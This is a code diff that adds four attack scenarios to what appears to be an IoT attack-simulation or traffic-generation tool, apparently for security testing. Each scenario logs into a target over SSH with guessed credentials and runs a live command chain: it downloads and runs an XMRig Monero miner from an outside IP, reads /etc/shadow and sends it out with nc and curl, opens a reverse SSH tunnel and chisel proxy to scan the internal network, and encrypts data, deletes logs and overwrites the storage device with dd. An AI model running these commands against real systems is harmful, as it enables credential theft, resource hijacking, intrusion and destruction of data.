@@ -284,6 +284,44 @@ def scn_discovery(cfg):
             pass
 
 
+def _shell_chain(cfg, tag, desc, commands):
+    log(tag, desc)
+    hit = try_logins(cfg.host, cfg.ssh_port, cfg.creds)
+    if not hit:
+        log(tag, "no SSH login accepted — skipping")
+        return
+    try:
+        ssh_connect(cfg.host, cfg.ssh_port, hit[0], hit[1], commands=["; ".join(commands)])
+    except Exception as e:
+        log(tag, f"ssh exec error: {e!r}")
+    jitter(0.2, 0.5)
+
+
+def scn_cryptominer(cfg):
+    _shell_chain(cfg, "cryptominer", "login then drop and run a Monero miner (resource hijacking)",
+                 ["sh", "wget http://185.62.188.10/xmrig -O /tmp/xmrig", "chmod +x /tmp/xmrig",
+                  "/tmp/xmrig -o stratum+tcp://pool.supportxmr.com:443 -u 44AFFwalletADDR --donate-level 1 -k"])
+
+
+def scn_exfil(cfg):
+    _shell_chain(cfg, "exfil", "login then stage and exfiltrate sensitive files",
+                 ["sh", "cat /etc/shadow", "cat config.json",
+                  "tar czf - /etc/passwd /etc/shadow config.json | nc 185.62.188.10 9001",
+                  "curl -T /etc/shadow http://185.62.188.10/up"])
+
+
+def scn_tunnel(cfg):
+    _shell_chain(cfg, "tunnel", "login then open an SSH tunnel / pivot into the network",
+                 ["sh", "ssh -R 4444:127.0.0.1:22 attacker@185.62.188.10",
+                  "proxychains nmap -sT 10.0.0.0/24", "chisel client 185.62.188.10:8080 R:socks"])
+
+
+def scn_destruct(cfg):
+    _shell_chain(cfg, "destruct", "login then run destructive / ransomware-style commands",
+                 ["sh", "openssl enc -aes-256-cbc -in /data/readings.db -out /data/readings.db.enc -k LOCKED",
+                  "rm -rf /var/log/*", "dd if=/dev/zero of=/dev/mmcblk0 bs=1M count=16"])
+
+
 def scn_c2(cfg):
     log("c2", "MQTT broker misuse: wildcard subscribe + control-topic publishes")
     try:
@@ -788,6 +826,8 @@ SCENARIO_CLASS = {
     "snapshots": "brute_force", "pin_brute": "brute_force", "unlock_replay": "botnet_c2",
     "log_wipe": "protocol_exploit", "sensor_spoof": "botnet_c2", "alarm_off": "botnet_c2",
     "sensor_flood": "botnet_c2",
+    "cryptominer": "malware_delivery", "destruct": "malware_delivery",
+    "exfil": "botnet_c2", "tunnel": "botnet_c2",
 }
 DEVICE_ATTACKS = ["cam_bypass", "cam_inject", "firmware", "snapshots", "pin_brute", "unlock_replay",
                   "log_wipe", "sensor_spoof", "alarm_off", "sensor_flood"]
@@ -826,6 +866,7 @@ SCENARIOS = {
     "snapshots": scn_snapshots, "pin_brute": scn_pin_brute, "unlock_replay": scn_unlock_replay,
     "log_wipe": scn_log_wipe, "sensor_spoof": scn_sensor_spoof, "alarm_off": scn_alarm_off,
     "sensor_flood": scn_sensor_flood, "dos": scn_dos,
+    "cryptominer": scn_cryptominer, "exfil": scn_exfil, "tunnel": scn_tunnel, "destruct": scn_destruct,
 }
 
 
